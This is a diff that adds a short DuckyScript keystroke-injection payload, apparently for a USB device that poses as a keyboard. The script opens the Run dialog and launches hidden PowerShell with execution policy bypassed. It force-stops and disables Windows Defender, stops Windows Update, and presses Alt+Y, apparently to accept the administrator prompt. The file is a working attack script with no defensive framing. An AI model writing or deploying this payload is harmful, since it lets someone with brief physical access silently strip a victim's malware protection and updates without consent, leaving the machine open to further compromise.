@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Stop-Service WinDefend -Force -EA 0;Set-Service
+STRING  WinDefend -StartupType Disabled -EA 0;Stop-Service wuauserv -Force -EA 0"
+ENTER
+DELAY 2500
+ALT y
